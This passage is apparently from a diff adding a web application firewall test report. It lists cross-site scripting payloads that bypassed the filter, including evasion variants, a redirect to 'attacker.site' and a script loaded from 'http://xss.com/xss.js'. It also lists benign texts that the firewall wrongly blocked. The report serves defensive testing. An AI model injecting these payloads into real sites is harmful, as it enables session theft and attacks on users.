+                "encoder": "Base64Flat",
+                "placeholder": "Base64Flat",
+                "status": 200,
+                "test_result": "failed"
+            },
+            {
+                "payload": "\u003cimg src=x onerror=alert(document.domain)\u003e/all",
+                "test_set": "owasp",
+                "test_case": "xss-scripting",
+                "encoder": "Base64Flat",
+                "placeholder": "Base64Flat",
+                "status": 200,
+                "test_result": "failed"
+            },
+            {
+                "payload": "\u003cimg src=x onerror=alert(document.domain)\u003e/all",
+                "test_set": "owasp",
+                "test_case": "xss-scripting",
+                "encoder": "Base64Flat",
+                "placeholder": "Base64Flat",
+                "status": 200,
+                "test_result": "failed"
+            },
+            {
+                "payload": "confirm.call(null,1)",
+                "test_set": "owasp",
+                "test_case": "xss-scripting",
+                "encoder": "Base64Flat",
+                "placeholder": "Base64Flat",
+                "status": 200,
+                "test_result": "failed"
+            },
+            {
+                "payload": "confirm.call(null,1)",
+                "test_set": "owasp",
+                "test_case": "xss-scripting",
+                "encoder": "Base64Flat",
+                "placeholder": "Base64Flat",
+                "status": 200,
+                "test_result": "failed"
+            },
+            {
+                "payload": "confirm.call(null,1)",
+                "test_set": "owasp",
+                "test_case": "xss-scripting",
+                "encoder": "Base64Flat",
+                "placeholder": "Base64Flat",
+                "status": 200,
+                "test_result": "failed"
+            },
+            {
+                "payload": "confirm.call(null,1)",
+                "test_set": "owasp",
+                "test_case": "xss-scripting",
+                "encoder": "URL",
+                "placeholder": "URL",
+                "status": 200,
+                "test_result": "failed"
+            },
+            {
+                "payload": "confirm.call(null,1)",
+                "test_set": "owasp",
+                "test_case": "xss-scripting",
+                "encoder": "URL",
+                "placeholder": "URL",
+                "status": 200,
+                "test_result": "failed"
+            },
+            {
+                "payload": "confirm.call(null,1)",
+                "test_set": "owasp",
+                "test_case": "xss-scripting",
+                "encoder": "URL",
+                "placeholder": "URL",
+                "status": 200,
+                "test_result": "failed"
+            },
+            {
+                "payload": "javascript:setInterval('ale'+'rt(document.domain)')",
+                "test_set": "owasp",
+                "test_case": "xss-scripting",
+                "encoder": "Base64Flat",
+                "placeholder": "Base64Flat",
+                "status": 200,
+                "test_result": "failed"
+            },
+            {
+                "payload": "javascript:setInterval('ale'+'rt(document.domain)')",
+                "test_set": "owasp",
+                "test_case": "xss-scripting",
+                "encoder": "Base64Flat",
+                "placeholder": "Base64Flat",
+                "status": 200,
+                "test_result": "failed"
+            },
+            {
+                "payload": "javascript:setInterval('ale'+'rt(document.domain)')",
+                "test_set": "owasp",
+                "test_case": "xss-scripting",
+                "encoder": "Base64Flat",
+                "placeholder": "Base64Flat",
+                "status": 200,
+                "test_result": "failed"
+            },
+            {
+                "payload": "javascript:setInterval('fet'+'ch(document.domain)')",
+                "test_set": "owasp",
+                "test_case": "xss-scripting",
+                "encoder": "Base64Flat",
+                "placeholder": "Base64Flat",
+                "status": 200,
+                "test_result": "failed"
+            },
+            {
+                "payload": "javascript:setInterval('fet'+'ch(document.domain)')",
+                "test_set": "owasp",
+                "test_case": "xss-scripting",
+                "encoder": "Base64Flat",
+                "placeholder": "Base64Flat",
+                "status": 200,
+                "test_result": "failed"
+            },
+            {
+                "payload": "javascript:setInterval('fet'+'ch(document.domain)')",
+                "test_set": "owasp",
+                "test_case": "xss-scripting",
+                "encoder": "Base64Flat",
+                "placeholder": "Base64Flat",
+                "status": 200,
+                "test_result": "failed"
+            },
+            {
+                "payload": "javascript:setInterval('con'+'firm(document.domain)')",
+                "test_set": "owasp",
+                "test_case": "xss-scripting",
+                "encoder": "Base64Flat",
+                "placeholder": "Base64Flat",
+                "status": 200,
+                "test_result": "failed"
+            },
+            {
+                "payload": "javascript:setInterval('con'+'firm(document.domain)')",
+                "test_set": "owasp",
+                "test_case": "xss-scripting",
+                "encoder": "Base64Flat",
+                "placeholder": "Base64Flat",
+                "status": 200,
+                "test_result": "failed"
+            },
+            {
+                "payload": "javascript:setInterval('con'+'firm(document.domain)')",
+                "test_set": "owasp",
+                "test_case": "xss-scripting",
+                "encoder": "Base64Flat",
+                "placeholder": "Base64Flat",
+                "status": 200,
+                "test_result": "failed"
+            },
+            {
+                "payload": "javascript:setInterval('prom'+'pt(document.domain)')",
+                "test_set": "owasp",
+                "test_case": "xss-scripting",
+                "encoder": "Base64Flat",
+                "placeholder": "Base64Flat",
+                "status": 200,
+                "test_result": "failed"
+            },
+            {
+                "payload": "javascript:setInterval('prom'+'pt(document.domain)')",
+                "test_set": "owasp",
+                "test_case": "xss-scripting",
+                "encoder": "Base64Flat",
+                "placeholder": "Base64Flat",
+                "status": 200,
+                "test_result": "failed"
+            },
+            {
+                "payload": "javascript:setInterval('prom'+'pt(document.domain)')",
+                "test_set": "owasp",
+                "test_case": "xss-scripting",
+                "encoder": "Base64Flat",
+                "placeholder": "Base64Flat",
+                "status": 200,
+                "test_result": "failed"
+            },
+            {
+                "payload": "alert.call(%20, \"XSS\");",
+                "test_set": "owasp",
+                "test_case": "xss-scripting",
+                "encoder": "Base64Flat",
+                "placeholder": "Base64Flat",
+                "status": 200,
+                "test_result": "failed"
+            },
+            {
+                "payload": "alert.call(%20, \"XSS\");",
+                "test_set": "owasp",
+                "test_case": "xss-scripting",
+                "encoder": "Base64Flat",
+                "placeholder": "Base64Flat",
+                "status": 200,
+                "test_result": "failed"
+            },
+            {
+                "payload": "alert.call(%20, \"XSS\");",
+                "test_set": "owasp",
+                "test_case": "xss-scripting",
+                "encoder": "Base64Flat",
+                "placeholder": "Base64Flat",
+                "status": 200,
+                "test_result": "failed"
+            },
+            {
+                "payload": "alert.call(%20, \"XSS\");",
+                "test_set": "owasp",
+                "test_case": "xss-scripting",
+                "encoder": "URL",
+                "placeholder": "URL",
+                "status": 200,
+                "test_result": "failed"
+            },
+            {
+                "payload": "alert.call(%20, \"XSS\");",
+                "test_set": "owasp",
+                "test_case": "xss-scripting",
+                "encoder": "URL",
+                "placeholder": "URL",
+                "status": 200,
+                "test_result": "failed"
+            },
+            {
+                "payload": "alert.call(%20, \"XSS\");",
+                "test_set": "owasp",
+                "test_case": "xss-scripting",
+                "encoder": "URL",
+                "placeholder": "URL",
+                "status": 200,
+                "test_result": "failed"
+            },
+            {
+                "payload": "(alert)(1)",
+                "test_set": "owasp",
+                "test_case": "xss-scripting",
+                "encoder": "Base64Flat",
+                "placeholder": "Base64Flat",
+                "status": 200,
+                "test_result": "failed"
+            },
+            {
+                "payload": "(alert)(1)",
+                "test_set": "owasp",
+                "test_case": "xss-scripting",
+                "encoder": "Base64Flat",
+                "placeholder": "Base64Flat",
+                "status": 200,
+                "test_result": "failed"
+            },
+            {
+                "payload": "(alert)(1)",
+                "test_set": "owasp",
+                "test_case": "xss-scripting",
+                "encoder": "Base64Flat",
+                "placeholder": "Base64Flat",
+                "status": 200,
+                "test_result": "failed"
+            },
+            {
+                "payload": "(alert)(1)",
+                "test_set": "owasp",
+                "test_case": "xss-scripting",
+                "encoder": "URL",
+                "placeholder": "URL",
+                "status": 200,
+                "test_result": "failed"
+            },
+            {
+                "payload": "(alert)(1)",
+                "test_set": "owasp",
+                "test_case": "xss-scripting",
+                "encoder": "URL",
+                "placeholder": "URL",
+                "status": 200,
+                "test_result": "failed"
+            },
+            {
+                "payload": "(alert)(1)",
+                "test_set": "owasp",
+                "test_case": "xss-scripting",
+                "encoder": "URL",
+                "placeholder": "URL",
+                "status": 200,
+                "test_result": "failed"
+            },
+            {
+                "payload": "\u003csvg/onload=alert(=RND=)//",
+                "test_set": "owasp",
+                "test_case": "xss-scripting",
+                "encoder": "Base64Flat",
+                "placeholder": "Base64Flat",
+                "status": 200,
+                "test_result": "failed"
+            },
+            {
+                "payload": "\u003csvg/onload=alert(=RND=)//",
+                "test_set": "owasp",
+                "test_case": "xss-scripting",
+                "encoder": "Base64Flat",
+                "placeholder": "Base64Flat",
+                "status": 200,
+                "test_result": "failed"
+            },
+            {
+                "payload": "\u003csvg/onload=alert(=RND=)//",
+                "test_set": "owasp",
+                "test_case": "xss-scripting",
+                "encoder": "Base64Flat",
+                "placeholder": "Base64Flat",
+                "status": 200,
+                "test_result": "failed"
+            },
+            {
+                "payload": "\"onClick=\"(prompt)(1)",
+                "test_set": "owasp",
+                "test_case": "xss-scripting",
+                "encoder": "Base64Flat",
+                "placeholder": "Base64Flat",
+                "status": 200,
+                "test_result": "failed"
+            },
+            {
+                "payload": "\"onClick=\"(prompt)(1)",
+                "test_set": "owasp",
+                "test_case": "xss-scripting",
+                "encoder": "Base64Flat",
+                "placeholder": "Base64Flat",
+                "status": 200,
+                "test_result": "failed"
+            },
+            {
+                "payload": "\"onClick=\"(prompt)(1)",
+                "test_set": "owasp",
+                "test_case": "xss-scripting",
+                "encoder": "Base64Flat",
+                "placeholder": "Base64Flat",
+                "status": 200,
+                "test_result": "failed"
+            },
+            {
+                "payload": "'\u003ealert(1)\u003c/script\u003e\u003cscript/1='",
+                "test_set": "owasp",
+                "test_case": "xss-scripting",
+                "encoder": "Base64Flat",
+                "placeholder": "Base64Flat",
+                "status": 200,
+                "test_result": "failed"
+            },
+            {
+                "payload": "'\u003ealert(1)\u003c/script\u003e\u003cscript/1='",
+                "test_set": "owasp",
+                "test_case": "xss-scripting",
+                "encoder": "Base64Flat",
+                "placeholder": "Base64Flat",
+                "status": 200,
+                "test_result": "failed"
+            },
+            {
+                "payload": "'\u003ealert(1)\u003c/script\u003e\u003cscript/1='",
+                "test_set": "owasp",
+                "test_case": "xss-scripting",
+                "encoder": "Base64Flat",
+                "placeholder": "Base64Flat",
+                "status": 200,
+                "test_result": "failed"
+            },
+            {
+                "payload": "\"//Onx=\"\"//onfocus=prompt(1)\u003e",
+                "test_set": "owasp",
+                "test_case": "xss-scripting",
+                "encoder": "Base64Flat",
+                "placeholder": "Base64Flat",
+                "status": 200,
+                "test_result": "failed"
+            },
+            {
+                "payload": "\"//Onx=\"\"//onfocus=prompt(1)\u003e",
+                "test_set": "owasp",
+                "test_case": "xss-scripting",
+                "encoder": "Base64Flat",
+                "placeholder": "Base64Flat",
+                "status": 200,
+                "test_result": "failed"
+            },
+            {
+                "payload": "\"//Onx=\"\"//onfocus=prompt(1)\u003e",
+                "test_set": "owasp",
+                "test_case": "xss-scripting",
+                "encoder": "Base64Flat",
+                "placeholder": "Base64Flat",
+                "status": 200,
+                "test_result": "failed"
+            },
+            {
+                "payload": "\"Onx=() onMouSeoVer=prompt(1)\u003e",
+                "test_set": "owasp",
+                "test_case": "xss-scripting",
+                "encoder": "Base64Flat",
+                "placeholder": "Base64Flat",
+                "status": 200,
+                "test_result": "failed"
+            },
+            {
+                "payload": "\"Onx=() onMouSeoVer=prompt(1)\u003e",
+                "test_set": "owasp",
+                "test_case": "xss-scripting",
+                "encoder": "Base64Flat",
+                "placeholder": "Base64Flat",
+                "status": 200,
+                "test_result": "failed"
+            },
+            {
+                "payload": "\"Onx=() onMouSeoVer=prompt(1)\u003e",
+                "test_set": "owasp",
+                "test_case": "xss-scripting",
+                "encoder": "Base64Flat",
+                "placeholder": "Base64Flat",
+                "status": 200,
+                "test_result": "failed"
+            },
+            {
+                "payload": "\"OnCliCk=\"(prompt`1`)",
+                "test_set": "owasp",
+                "test_case": "xss-scripting",
+                "encoder": "Base64Flat",
+                "placeholder": "Base64Flat",
+                "status": 200,
+                "test_result": "failed"
+            },
+            {
+                "payload": "\"OnCliCk=\"(prompt`1`)",
+                "test_set": "owasp",
+                "test_case": "xss-scripting",
+                "encoder": "Base64Flat",
+                "placeholder": "Base64Flat",
+                "status": 200,
+                "test_result": "failed"
+            },
+            {
+                "payload": "\"OnCliCk=\"(prompt`1`)",
+                "test_set": "owasp",
+                "test_case": "xss-scripting",
+                "encoder": "Base64Flat",
+                "placeholder": "Base64Flat",
+                "status": 200,
+                "test_result": "failed"
+            },
+            {
+                "payload": "prompt.call(null,1)",
+                "test_set": "owasp",
+                "test_case": "xss-scripting",
+                "encoder": "Base64Flat",
+                "placeholder": "Base64Flat",
+                "status": 200,
+                "test_result": "failed"
+            },
+            {
+                "payload": "prompt.call(null,1)",
+                "test_set": "owasp",
+                "test_case": "xss-scripting",
+                "encoder": "Base64Flat",
+                "placeholder": "Base64Flat",
+                "status": 200,
+                "test_result": "failed"
+            },
+            {
+                "payload": "prompt.call(null,1)",
+                "test_set": "owasp",
+                "test_case": "xss-scripting",
+                "encoder": "Base64Flat",
+                "placeholder": "Base64Flat",
+                "status": 200,
+                "test_result": "failed"
+            },
+            {
+                "payload": "prompt.call(null,1)",
+                "test_set": "owasp",
+                "test_case": "xss-scripting",
+                "encoder": "URL",
+                "placeholder": "URL",
+                "status": 200,
+                "test_result": "failed"
+            },
+            {
+                "payload": "prompt.call(null,1)",
+                "test_set": "owasp",
+                "test_case": "xss-scripting",
+                "encoder": "URL",
+                "placeholder": "URL",
+                "status": 200,
+                "test_result": "failed"
+            },
+            {
+                "payload": "prompt.call(null,1)",
+                "test_set": "owasp",
+                "test_case": "xss-scripting",
+                "encoder": "URL",
+                "placeholder": "URL",
+                "status": 200,
+                "test_result": "failed"
+            },
+            {
+                "payload": "alert.apply(null, [1])",
+                "test_set": "owasp",
+                "test_case": "xss-scripting",
+                "encoder": "Base64Flat",
+                "placeholder": "Base64Flat",
+                "status": 200,
+                "test_result": "failed"
+            },
+            {
+                "payload": "alert.apply(null, [1])",
+                "test_set": "owasp",
+                "test_case": "xss-scripting",
+                "encoder": "Base64Flat",
+                "placeholder": "Base64Flat",
+                "status": 200,
+                "test_result": "failed"
+            },
+            {
+                "payload": "alert.apply(null, [1])",
+                "test_set": "owasp",
+                "test_case": "xss-scripting",
+                "encoder": "Base64Flat",
+                "placeholder": "Base64Flat",
+                "status": 200,
+                "test_result": "failed"
+            },
+            {
+                "payload": "alert.apply(null, [1])",
+                "test_set": "owasp",
+                "test_case": "xss-scripting",
+                "encoder": "URL",
+                "placeholder": "URL",
+                "status": 200,
+                "test_result": "failed"
+            },
+            {
+                "payload": "alert.apply(null, [1])",
+                "test_set": "owasp",
+                "test_case": "xss-scripting",
+                "encoder": "URL",
+                "placeholder": "URL",
+                "status": 200,
+                "test_result": "failed"
+            },
+            {
+                "payload": "alert.apply(null, [1])",
+                "test_set": "owasp",
+                "test_case": "xss-scripting",
+                "encoder": "URL",
+                "placeholder": "URL",
+                "status": 200,
+                "test_result": "failed"
+            },
+            {
+                "payload": "\u0026lt;svg/onload\u0026equals;alert(1)\u0026gt;",
+                "test_set": "owasp",
+                "test_case": "xss-scripting",
+                "encoder": "Base64Flat",
+                "placeholder": "Base64Flat",
+                "status": 200,
+                "test_result": "failed"
+            },
+            {
+                "payload": "\u0026lt;svg/onload\u0026equals;alert(1)\u0026gt;",
+                "test_set": "owasp",
+                "test_case": "xss-scripting",
+                "encoder": "Base64Flat",
+                "placeholder": "Base64Flat",
+                "status": 200,
+                "test_result": "failed"
+            },
+            {
+                "payload": "\u0026lt;svg/onload\u0026equals;alert(1)\u0026gt;",
+                "test_set": "owasp",
+                "test_case": "xss-scripting",
+                "encoder": "Base64Flat",
+                "placeholder": "Base64Flat",
+                "status": 200,
+                "test_result": "failed"
+            },
+            {
+                "payload": "\\\"autof\u003cx\u003eocus o\u003cx\u003enfocus=alert\u003cx\u003e(1)//",
+                "test_set": "owasp",
+                "test_case": "xss-scripting",
+                "encoder": "Base64Flat",
+                "placeholder": "Base64Flat",
+                "status": 200,
+                "test_result": "failed"
+            },
+            {
+                "payload": "\\\"autof\u003cx\u003eocus o\u003cx\u003enfocus=alert\u003cx\u003e(1)//",
+                "test_set": "owasp",
+                "test_case": "xss-scripting",
+                "encoder": "Base64Flat",
+                "placeholder": "Base64Flat",
+                "status": 200,
+                "test_result": "failed"
+            },
+            {
+                "payload": "\\\"autof\u003cx\u003eocus o\u003cx\u003enfocus=alert\u003cx\u003e(1)//",
+                "test_set": "owasp",
+                "test_case": "xss-scripting",
+                "encoder": "Base64Flat",
+                "placeholder": "Base64Flat",
+                "status": 200,
+                "test_result": "failed"
+            },
+            {
+                "payload": "\"\u003e\u003cp only=1337 onmouseenter=window.location.href=//attacker.site\u003e",
+                "test_set": "owasp",
+                "test_case": "xss-scripting",
+                "encoder": "Base64Flat",
+                "placeholder": "Base64Flat",
+                "status": 200,
+                "test_result": "failed"
+            },
+            {
+                "payload": "\"\u003e\u003cp only=1337 onmouseenter=window.location.href=//attacker.site\u003e",
+                "test_set": "owasp",
+                "test_case": "xss-scripting",
+                "encoder": "Base64Flat",
+                "placeholder": "Base64Flat",
+                "status": 200,
+                "test_result": "failed"
+            },
+            {
+                "payload": "\"\u003e\u003cp only=1337 onmouseenter=window.location.href=//attacker.site\u003e",
+                "test_set": "owasp",
+                "test_case": "xss-scripting",
+                "encoder": "Base64Flat",
+                "placeholder": "Base64Flat",
+                "status": 200,
+                "test_result": "failed"
+            },
+            {
+                "payload": "\"\u003e\u003csvg onmouseover=\"confirm\u0026#0000000040document.domain)",
+                "test_set": "owasp",
+                "test_case": "xss-scripting",
+                "encoder": "Base64Flat",
+                "placeholder": "Base64Flat",
+                "status": 200,
+                "test_result": "failed"
+            },
+            {
+                "payload": "\"\u003e\u003csvg onmouseover=\"confirm\u0026#0000000040document.domain)",
+                "test_set": "owasp",
+                "test_case": "xss-scripting",
+                "encoder": "Base64Flat",
+                "placeholder": "Base64Flat",
+                "status": 200,
+                "test_result": "failed"
+            },
+            {
+                "payload": "\"\u003e\u003csvg onmouseover=\"confirm\u0026#0000000040document.domain)",
+                "test_set": "owasp",
+                "test_case": "xss-scripting",
+                "encoder": "Base64Flat",
+                "placeholder": "Base64Flat",
+                "status": 200,
+                "test_result": "failed"
+            },
+            {
+                "payload": "\u003c\u003cscr\u0000ipt/src=http://xss.com/xss.js\u003e\u003c/script",
+                "test_set": "owasp",
+                "test_case": "xss-scripting",
+                "encoder": "Base64Flat",
+                "placeholder": "Base64Flat",
+                "status": 200,
+                "test_result": "failed"
+            },
+            {
+                "payload": "\u003c\u003cscr\u0000ipt/src=http://xss.com/xss.js\u003e\u003c/script",
+                "test_set": "owasp",
+                "test_case": "xss-scripting",
+                "encoder": "Base64Flat",
+                "placeholder": "Base64Flat",
+                "status": 200,
+                "test_result": "failed"
+            },
+            {
+                "payload": "\u003c\u003cscr\u0000ipt/src=http://xss.com/xss.js\u003e\u003c/script",
+                "test_set": "owasp",
+                "test_case": "xss-scripting",
+                "encoder": "Base64Flat",
+                "placeholder": "Base64Flat",
+                "status": 200,
+                "test_result": "failed"
+            },
+            {
+                "payload": "'-alert(1)//",
+                "test_set": "owasp",
+                "test_case": "xss-scripting",
+                "encoder": "Base64Flat",
+                "placeholder": "Base64Flat",
+                "status": 200,
+                "test_result": "failed"
+            },
+            {
+                "payload": "'-alert(1)//",
+                "test_set": "owasp",
+                "test_case": "xss-scripting",
+                "encoder": "Base64Flat",
+                "placeholder": "Base64Flat",
+                "status": 200,
+                "test_result": "failed"
+            },
+            {
+                "payload": "'-alert(1)//",
+                "test_set": "owasp",
+                "test_case": "xss-scripting",
+                "encoder": "Base64Flat",
+                "placeholder": "Base64Flat",
+                "status": 200,
+                "test_result": "failed"
+            },
+            {
+                "payload": "confirm.call(null,1)",
+                "test_set": "owasp-api",
+                "test_case": "rest",
+                "encoder": "Plain",
+                "placeholder": "Plain",
+                "status": 200,
+                "test_result": "failed"
+            },
+            {
+                "payload": "alert.call(%20, \"XSS\");",
+                "test_set": "owasp-api",
+                "test_case": "rest",
+                "encoder": "Plain",
+                "placeholder": "Plain",
+                "status": 200,
+                "test_result": "failed"
+            },
+            {
+                "payload": "alert.apply(null, [1])",
+                "test_set": "owasp-api",
+                "test_case": "rest",
+                "encoder": "Plain",
+                "placeholder": "Plain",
+                "status": 200,
+                "test_result": "failed"
+            },
+            {
+                "payload": "confirm.call(null,1)",
+                "test_set": "owasp-api",
+                "test_case": "soap",
+                "encoder": "Plain",
+                "placeholder": "Plain",
+                "status": 200,
+                "test_result": "failed"
+            },
+            {
+                "payload": "alert.call(%20, \"XSS\");",
+                "test_set": "owasp-api",
+                "test_case": "soap",
+                "encoder": "Plain",
+                "placeholder": "Plain",
+                "status": 200,
+                "test_result": "failed"
+            },
+            {
+                "payload": "alert.apply(null, [1])",
+                "test_set": "owasp-api",
+                "test_case": "soap",
+                "encoder": "Plain",
+                "placeholder": "Plain",
+                "status": 200,
+                "test_result": "failed"
+            }
+        ]
+    },
+    "true_negative_tests_payloads": {
+        "blocked": [
+            {
+                "payload": "union was a great select",
+                "test_set": "false-pos",
+                "test_case": "texts",
+                "encoder": "URL",
+                "placeholder": "URL",
+                "status": 403,
+                "test_result": "failed"
+            },
+            {
+                "payload": "union was a great select",
+                "test_set": "false-pos",
+                "test_case": "texts",
+                "encoder": "URL",
+                "placeholder": "URL",
+                "status": 403,
+                "test_result": "failed"
+            },
+            {
+                "payload": "union was a great select",
+                "test_set": "false-pos",
+                "test_case": "texts",
+                "encoder": "URL",
+                "placeholder": "URL",
+                "status": 403,
+                "test_result": "failed"
+            },
+            {
+                "payload": "h2\u003ch1",
+                "test_set": "false-pos",
+                "test_case": "texts",
+                "encoder": "URL",
+                "placeholder": "URL",
+                "status": 403,
+                "test_result": "failed"
+            },
+            {
+                "payload": "D'or 1st parfume",
+                "test_set": "false-pos",
+                "test_case": "texts",
+                "encoder": "URL",
+                "placeholder": "URL",
+                "status": 403,
+                "test_result": "failed"
+            },
+            {
+                "payload": "1) a-b=c",
+                "test_set": "false-pos",
+                "test_case": "texts",
+                "encoder": "URL",
+                "placeholder": "URL",
+                "status": 403,
+                "test_result": "failed"
+            },
+            {
+                "payload": "john+or@var.es",
+                "test_set": "false-pos",
+                "test_case": "texts",
+                "encoder": "URL",
+                "placeholder": "URL",
+                "status": 403,
+                "test_result": "failed"
+            },
+            {
+                "payload": "john+or@var.es",
+                "test_set": "false-pos",
+                "test_case": "texts",
+                "encoder": "URL",
+                "placeholder": "URL",
+                "status": 403,
+                "test_result": "failed"
+            },
+            {
+                "payload": "john+or@var.es",
+                "test_set": "false-pos",
+                "test_case": "texts",
+                "encoder": "URL",
+                "placeholder": "URL",
+                "status": 403,
+                "test_result": "failed"
+            },
+            {
+                "payload": "DEAR FINN,--I think it would do; copy should reach us second post",
+                "test_set": "false-pos",
+                "test_case": "texts",
+                "encoder": "URL",
+                "placeholder": "URL",
+                "status": 403,
+                "test_result": "failed"
+            },
+            {
+                "payload": "The Senora found herself a heroine; more than that, she became aware",
+                "test_set": "false-pos",
+                "test_case": "texts",
+                "encoder": "URL",
+                "placeholder": "URL",
+                "status": 403,
+                "test_result": "failed"
+            },
+            {
+                "payload": "time he came.",
+                "test_set": "false-pos",
+                "test_case": "texts",
+                "encoder": "URL",
+                "placeholder": "URL",
+                "status": 403,
+                "test_result": "failed"
+            },
+            {
+                "payload": "echo in the mirror",
+                "test_set": "false-pos",
+                "test_case": "texts",
+                "encoder": "URL",
+                "placeholder": "URL",
+                "status": 403,
+                "test_result": "failed"
+            },
+            {
+                "payload": "curl and divergence",
+                "test_set": "false-pos",
+                "test_case": "texts",
+                "encoder": "URL",
+                "placeholder": "URL",
+                "status": 403,
+                "test_result": "failed"
+            },
+            {
+                "payload": "exec noun",
+                "test_set": "false-pos",
+                "test_case": "texts",
+                "encoder": "URL",
+                "placeholder": "URL",
+                "status": 403,
+                "test_result": "failed"
+            },
+            {
+                "payload": "bash away in the gym",
+                "test_set": "false-pos",
+                "test_case": "texts",
+                "encoder": "URL",
+                "placeholder": "URL",
+                "status": 403,
+                "test_result": "failed"
+            },
+            {
+                "payload": "zsh is the best!",
+                "test_set": "false-pos",
+                "test_case": "texts",
+                "encoder": "URL",
+                "placeholder": "URL",
+                "status": 403,
+                "test_result": "failed"
+            },
+            {
+                "payload": "zsh is the best!",
+                "test_set": "false-pos",
+                "test_case": "texts",
+                "encoder": "URL",
+                "placeholder": "URL",
+                "status": 403,
+                "test_result": "failed"
+            },
+            {
+                "payload": "zsh is the best!",
+                "test_set": "false-pos",
+                "test_case": "texts",
+                "encoder": "URL",
+                "placeholder": "URL",
+                "status": 403,
+                "test_result": "failed"
+            },
+            {
+                "payload": "java lang courses",
+                "test_set": "false-pos",
+                "test_case": "texts",
+                "encoder": "URL",
+                "placeholder": "URL",
+                "status": 403,
+                "test_result": "failed"
+            },
+            {
+                "payload": "JavaScript: Basics of JavaScript Language",
+                "test_set": "false-pos",
+                "test_case": "texts",
+                "encoder": "URL",
+                "placeholder": "URL",
+                "status": 403,
+                "test_result": "failed"
+            },
+            {
+                "payload": "JavaScript: Basics of JavaScript Language",
+                "test_set": "false-pos",
+                "test_case": "texts",
+                "encoder": "URL",
+                "placeholder": "URL",
+                "status": 403,
+                "test_result": "failed"
+            },
+            {
+                "payload": "JavaScript: Basics of JavaScript Language",
+                "test_set": "false-pos",
+                "test_case": "texts",
+                "encoder": "URL",
+                "placeholder": "URL",
+                "status": 403,
+                "test_result": "failed"
+            },
+            {
+                "payload": "ls 300 lexus",
+                "test_set": "false-pos",
+                "test_case": "texts",
+                "encoder": "URL",
+                "placeholder": "URL",
+                "status": 403,
+                "test_result": "failed"
+            },
+            {
+                "payload": "ls 300 lexus",
+                "test_set": "false-pos",
+                "test_case": "texts",
+                "encoder": "URL",
+                "placeholder": "URL",
+                "status": 403,
+                "test_result": "failed"
+            },
+            {
+                "payload": "ls 300 lexus",
+                "test_set": "false-pos",
+                "test_case": "texts",
+                "encoder": "URL",
+                "placeholder": "URL",
+                "status": 403,
+                "test_result": "failed"
+            },
+            {
+                "payload": "nc 8000 controller",
+                "test_set": "false-pos",
+                "test_case": "texts",
+                "encoder": "URL",
+                "placeholder": "URL",
+                "status": 403,
+                "test_result": "failed"
+            },
+            {
+                "payload": "I would like to be notified when the ASIN: B07JJS7WY7 is back in stock.",
+                "test_set": "false-pos",
+                "test_case": "texts",
+                "encoder": "URL",
+                "placeholder": "URL",
+                "status": 403,
+                "test_result": "failed"
+            },
+            {
+                "payload": "=Can I please adjust_campaign:sign?",
+                "test_set": "false-pos",
+                "test_case": "texts",
+                "encoder": "URL",
+                "placeholder": "URL",
+                "status": 403,
+                "test_result": "failed"
+            },
+            {
+                "payload": "}I would like to request the /cc serviceCode with the parameter: serviceCode|{}",
+                "test_set": "false-pos",
+                "test_case": "texts",
+                "encoder": "URL",
+                "placeholder": "URL",
+                "status": 403,
+                "test_result": "failed"
+            },
+            {
+                "payload": "If the subject parameter is greater than 0, then return a list of all articles with that subject.",
+                "test_set": "false-pos",
+                "test_case": "texts",
+                "encoder": "URL",
+                "placeholder": "URL",
+                "status": 403,
+                "test_result": "failed"
+            },
+            {
+                "payload": "url=http://www.example.com/tan?usp=4#8",
+                "test_set": "false-pos",
+                "test_case": "texts",
+                "encoder": "URL",
+                "placeholder": "URL",
+                "status": 403,
+                "test_result": "failed"
+            },
+            {
+                "payload": "\u003eurl=/pi?mode=\u003c;\u003e",
+                "test_set": "false-pos",
+                "test_case": "texts",
+                "encoder": "URL",
+                "placeholder": "URL",
+                "status": 403,
+                "test_result": "failed"
+            },
+            {
+                "payload": "I would like to request a random number between 1 and 10, please.",
+                "test_set": "false-pos",
+                "test_case": "texts",
+                "encoder": "URL",
+                "placeholder": "URL",
+                "status": 403,
+                "test_result": "failed"
+            },
+            {
+                "payload": "I would like to request the bin with app_id: (]",
+                "test_set": "false-pos",
+                "test_case": "texts",
+                "encoder": "URL",
+                "placeholder": "URL",
+                "status": 403,
+                "test_result": "failed"
+            },
+            {
+                "payload": "url=https://api.twitter.com/1.1/statuses/user_timeline.json?screen_name=twitterapi\u0026count=2\u0026include_rts=1\u0026exclude_replies=1",
+                "test_set": "false-pos",
+                "test_case": "texts",
+                "encoder": "URL",
+                "placeholder": "URL",
+                "status": 403,
+                "test_result": "failed"
+            },
+            {
+                "payload": ")I would like to request information about the address: (#)saddr for the next minute.",
+                "test_set": "false-pos",
+                "test_case": "texts",
+                "encoder": "URL",
+                "placeholder": "URL",
+                "status": 403,
+                "test_result": "failed"
+            },
+            {
+                "payload": "I would like to keep-alive my connection and have the full_text of the article, please.",
+                "test_set": "false-pos",
+                "test_case": "texts",
+                "encoder": "URL",
+                "placeholder": "URL",
+                "status": 403,
+                "test_result": "failed"
+            },
+            {
+                "payload": "MKCALENDAR cursor:I would like to create a new calendar called \"cursor\" please.",
+                "test_set": "false-pos",
+                "test_case": "texts",
+                "encoder": "URL",
+                "placeholder": "URL",
+                "status": 403,
+                "test_result": "failed"
+            },
+            {
+                "payload": "lhttps://www.instagram.com/p/B_uHgI7lY0Z/?igshid=1m7xkk7a9v6z4\u0026utm_source=ig_web_copy_linkCan I please get the id for the user that I am trying to follow?",
+                "test_set": "false-pos",
+                "test_case": "texts",
+                "encoder": "URL",
+                "placeholder": "URL",
+                "status": 403,
+                "test_result": "failed"
+            },
+            {
+                "payload": "DELETE 75oBC$",
+                "test_set": "false-pos",
+                "test_case": "texts",
+                "encoder": "URL",
+                "placeholder": "URL",
+                "status": 403,
+                "test_result": "failed"
+            },
+            {
+                "payload": "The parameter 5 is\u0026|.",
+                "test_set": "false-pos",
+                "test_case": "texts",
+                "encoder": "URL",
+                "placeholder": "URL",
+                "status": 403,
+                "test_result": "failed"
+            },
+            {
+                "payload": "and =IS=C5HF95_=",
+                "test_set": "false-pos",
+                "test_case": "texts",
+                "encoder": "URL",
+                "placeholder": "URL",
+                "status": 403,
+                "test_result": "failed"
+            },
+            {
+                "payload": "and \u0026IN=color\u0026=",
+                "test_set": "false-pos",
+                "test_case": "texts",
+                "encoder": "URL",
+                "placeholder": "URL",
+                "status": 403,
+                "test_result": "failed"
+            },
+            {
+                "payload": "I would like to request information about the idv_msdb database.",
+                "test_set": "false-pos",
+                "test_case": "texts",
+                "encoder": "URL",
+                "placeholder": "URL",
+                "status": 403,
+                "test_result": "failed"
+            },
+            {
+                "payload": "url=/?usr=subject;-",
